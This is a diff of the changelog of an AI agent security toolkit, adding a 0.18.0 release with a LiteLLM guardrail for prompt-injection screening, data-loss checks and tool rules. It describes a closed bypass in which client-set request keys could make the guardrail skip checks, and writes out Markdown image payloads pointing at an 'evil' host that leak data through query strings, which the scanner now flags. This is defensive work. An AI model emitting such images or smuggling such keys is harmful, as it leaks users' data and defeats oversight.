@@ -4,6 +4,8 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 
 ## [Unreleased]
 
+## [0.18.0] - 2026-12-10
+
 ### Added
 - LiteLLM proxy guardrail: `agentsec.integrations.litellm.AgentsecGuardrail` applies prompt-injection screening, DLP, ToolGuard (tool allowlist, argument rules, taint), OutputGuard and the hash-chained audit log to LiteLLM requests and answers (chat, completions, Responses, Anthropic messages, embeddings; streamed or not), in `enforce` or `monitor` mode. Starts only on LiteLLM 1.113.0 and 1.113.0rc1 (the v1.113.0-rc.1 image); see docs/LITELLM.md and `examples/litellm/`.
 - It fails closed: bad or weakening settings stop startup; a check error or timeout refuses the request; streams are buffered, checked whole and replayed unchanged or refused before the first byte; request fields, tool shapes, hosted-tool switches and stream framing it does not understand are refused, not passed.
@@ -11,7 +13,8 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 - Startup refuses any LiteLLM other than 1.113.0 and 1.113.0rc1 (the gate patches an internal method; every upgrade needs an agentsec change), and `LITELLM_RUST_FIRST` or `_LITELLM_GATEWAY_SUPERVISED` set to any value (LiteLLM's Rust gateway, which runs no Python hooks). The preflight checks both.
 - `agentsec_unguarded_call_types` accepts either spelling of a call type (`transcription`, `atranscription`) and exempts it in both the request hook and the gate; a name whose other spelling is a checked call type (`aanthropic_messages`) stops startup.
 - `python -m agentsec.integrations.litellm_preflight`: checks the LiteLLM config with LiteLLM's own parsers before start, so a guardrail entry LiteLLM would skip never starts an unguarded proxy. The example Docker image runs it as its entrypoint.
-
+- Hardening: the gate and the tripwire trust only marks a client cannot set. LiteLLM copies unknown top-level request keys into `model_call_details`, so body keys named `litellm_no_upstream_llm_call`, `agentsec_final_checked` or `cache_hit` could make the gate skip a body or the tripwire pass an unchecked answer when the gate runs without the request hook (which refuses those keys). The no-upstream skip now applies only when LiteLLM's proxy failure handler sets it, and the tripwire reads only agentsec's own typed mark and the response's hidden `cache_hit`.
+- The `[litellm]` extra pins `litellm[proxy]==1.113.0`, the version the guardrail starts on; it allowed `>=1.113,<2`, so the extra could install a LiteLLM the guardrail refuses.
 - The gate avoids refusing what the request hook passed: a chat-template prompt is screened one message at a time; weak injection signals in strings the request hook screened apart do not add up after a mapper joins them (text parts, tool descriptions, merged system turns, Gemini and bridge routes); decoded JSON values may start with a `## System` heading; LiteLLM's watsonx `token` copy of the call's own bearer is not DLP-matched; call types in `agentsec_unguarded_call_types` pass the tripwire; text over the scan limit is scanned in overlapping windows by both layers instead of refused.
 
 ### Changed
@@ -19,6 +22,8 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 
 ### Fixed
 - `InjectionScanner`: the `exfil_markdown` signal now flags three Markdown image forms that still make a renderer fetch an attacker URL with a query: an image whose alt text holds brackets or another image (`![x ![b](u) y](https://evil/p?d=…)`), an angle-bracket or space-led destination (`![x](<https://evil/p?d=…>)`), and a reference-style image (`![x][r]` or `![r]` with `[r]: https://evil/p?d=…`). The reference check does not match labels, so text with any image reference and an unrelated reference definition that has a query is flagged too.
+
+- `InjectionScanner`: `exfil_markdown` now reads an inline image destination as CommonMark does: balanced or backslash-escaped parentheses, `]` and `](` inside it, and `)` inside an angle-bracket destination no longer end the URL before its query (`![a](https://evil/(x)?d=…)`, `![a](https://evil/](x)?d=…)`). It stops at whitespace, and nesting past eight levels counts as a hit, which keeps the check linear.
 
 ### Known limits (LiteLLM guardrail)
 - Credential header values and a top-level `api_key` are not checked; DLP is pattern-based; routes LiteLLM runs no guardrail hooks for are closed only by `general_settings.allowed_routes`; provider headers on streamed answers are not checked. See docs/LITELLM.md.
@@ -498,7 +503,13 @@ Tagged but never released; use 0.4.1.
 ### Security
 - Closed bypasses found in a security review of the toolkit (see the commit history for details).
 
-[Unreleased]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.15.1...HEAD
+[Unreleased]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.18.0...HEAD
+[0.18.0]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.17.1...v0.18.0
+[0.17.1]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.17.0...v0.17.1
+[0.17.0]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.16.2...v0.17.0
+[0.16.2]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.16.1...v0.16.2
+[0.16.1]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.16.0...v0.16.1
+[0.16.0]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.15.1...v0.16.0
 [0.15.1]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.15.0...v0.15.1
 [0.15.0]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.14.1...v0.15.0
 [0.14.1]: https://github.com/DustyStudy/ai-agent-security-toolkit/compare/v0.14.0...v0.14.1
